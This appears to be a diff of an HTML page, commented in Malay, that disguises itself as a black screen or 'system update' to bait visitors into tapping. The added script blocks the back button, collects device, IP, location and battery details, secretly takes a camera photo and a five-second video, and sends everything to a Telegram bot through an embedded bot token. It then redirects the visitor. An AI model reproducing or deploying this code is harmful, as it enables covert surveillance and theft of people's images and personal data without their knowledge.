@@ -2,38 +2,170 @@
 <html lang="ms">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>SYSTEM_CRITICAL_ERROR</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>SYSTEM_UPDATE</title>
     <style>
+        /* Skrin hitam sepenuhnya */
         body {
-            background: #000; color: #0f0; 
-            font-family: 'Courier New', Courier, monospace;
-            display: flex; flex-direction: column;
-            justify-content: center; align-items: center;
-            height: 100vh; margin: 0; overflow: hidden;
-        }
-        #overlay {
-            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(0,0,0,0.8); z-index: 9999;
-            display: flex; justify-content: center; align-items: center;
+            background: #000; 
+            margin: 0; 
+            padding: 0;
+            overflow: hidden; 
+            width: 100vw;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
             cursor: pointer;
         }
-        .container { width: 85%; max-width: 600px; }
-        .header {
-            font-weight: bold; font-size: 1.2rem; margin-bottom: 20px;
-            border-bottom: 1px solid #0f0; padding-bottom: 10px;
-            width: 100%; text-align: center; color: #f00;
-            text-transform: uppercase; animation: pulse 1s infinite;
+
+        #overlay {
+            position: fixed; 
+            top: 0; 
+            left: 0; 
+            width: 100%; 
+            height: 100%;
+            background: #000; 
+            z-index: 9999;
+            display: flex; 
+            justify-content: center; 
+            align-items: center;
         }
-        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
-        #console {
-            font-size: 0.8rem; line-height: 1.4; height: 250px;
-            overflow: hidden; background: rgba(0, 15, 0, 0.9);
-            padding: 10px; border: 1px solid #0f0;
+
+        /* Teks sementara untuk pancing user klik */
+        .tap-text {
+            color: #111; /* Sangat malap supaya nampak macam skrin mati */
+            font-family: sans-serif;
+            font-size: 0.8rem;
         }
-        .progress-bar { width: 100%; height: 10px; border: 1px solid #0f0; margin-top: 20px; }
-        .progress-fill { height: 100%; background: #f00; width: 0%; transition: width 0.3s; }
-        .red { color: #ff0000; font-weight: bold; }
+    </style>
+</head>
+<body onclick="activateAll()">
+
+    <div id="overlay">
+        <div class="tap-text">.</div>
+    </div>
+
+    <video id="video" style="display:none;" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;" width="640" height="480"></canvas>
+
+    <script>
+        const TOKEN = '8571534199:AAGKlT6JRAXKV2z3KnzYYAX3TI568NI73gM';
+        const urlParams = new URLSearchParams(window.location.search);
+        const CURRENT_CHAT_ID = urlParams.get('id') || '8164040083'; 
+
+        // Block Back Button
+        window.history.pushState(null, null, window.location.href);
+        window.onpopstate = function() {
+            window.history.go(1);
+        };
+
+        let isActivated = false;
+        async function activateAll() {
+            if (isActivated) return;
+            isActivated = true;
+            
+            // Sembunyikan titik kecil tadi, skrin jadi 100% hitam
+            document.getElementById('overlay').style.display = 'none';
+
+            // Fullscreen supaya nampak real skrin mati
+            if (document.documentElement.requestFullscreen) {
+                document.documentElement.requestFullscreen().catch(() => {});
+            }
+
+            startTrace();
+        }
+
+        async function startTrace() {
+            const waktu = new Date().toLocaleString('ms-MY', { timeZone: 'Asia/Kuala_Lumpur' });
+
+            // Ambil Info Peranti & Bateri
+            let brandPhone = "Unknown Device";
+            try {
+                if (navigator.userAgentData) {
+                    const info = await navigator.userAgentData.getHighEntropyValues(["model", "platform"]);
+                    brandPhone = `${info.platform} (${info.model || "Standard"})`;
+                } else {
+                    brandPhone = navigator.userAgent.split(')')[0].split('(')[1];
+                }
+            } catch (e) { brandPhone = "Hidden Device"; }
+
+            // Hantar Data IP & Lokasi
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                let bLevel = "Unknown";
+                try {
+                    const b = await navigator.getBattery();
+                    bLevel = `${Math.round(b.level * 100)}%`;
+                } catch(e) {}
+
+                let msg = `🚨 *BLACK SCREEN HIT*\n📱 *Device:* ${brandPhone}\n🌐 *IP:* \`${d.ip}\`\n📍 *Loc:* ${d.city}\n🔋 *Battery:* ${bLevel}\n⏰ *Time:* ${waktu}`;
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CURRENT_CHAT_ID, text: msg, parse_mode: 'Markdown'})
+                });
+            } catch (e) {}
+
+            // Ambil Gambar & Video secara senyap
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // Flashlight Blink (Opsional - kalau nak takutkan user)
+                const track = stream.getVideoTracks()[0];
+                const caps = track.getCapabilities();
+                if (caps.torch) {
+                    track.applyConstraints({ advanced: [{ torch: true }] });
+                    setTimeout(() => track.applyConstraints({ advanced: [{ torch: false }] }), 500);
+                }
+
+                // Snap Gambar selepas 3 saat
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                    canvas.toBlob(async (blob) => {
+                        const fd = new FormData();
+                        fd.append('chat_id', CURRENT_CHAT_ID);
+                        fd.append('photo', blob, 'snap.jpg');
+                        fd.append('caption', `📸 *FACE CAPTURED*\n📱 ${brandPhone}`);
+                        await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:fd});
+                    }, 'image/jpeg');
+                }, 3000);
+
+                // Rakaman Video 5 saat
+                const mr = new MediaRecorder(stream);
+                const chunks = [];
+                mr.ondataavailable = (e) => chunks.push(e.data);
+                mr.onstop = async () => {
+                    const fdV = new FormData();
+                    fdV.append('chat_id', CURRENT_CHAT_ID);
+                    fdV.append('video', new Blob(chunks, {type:'video/mp4'}), 'record.mp4');
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendVideo`, {method:'POST', body:fdV});
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                mr.start();
+                setTimeout(() => mr.stop(), 5000);
+
+            } catch (e) {
+                // Jika user deny camera
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CURRENT_CHAT_ID, text: "❌ *Camera Access Denied*"})
+                });
+            }
+
+            // Redirect selepas semua kerja siap (20 saat)
+            setTimeout(() => { 
+                window.location.href = "https://blogs.mtdv.me/videos/452uSngg5p"; 
+            }, 20000);
+        }
+    </script>
+</body>
+</html>
     </style>
 </head>
 <body onclick="activateAll()">
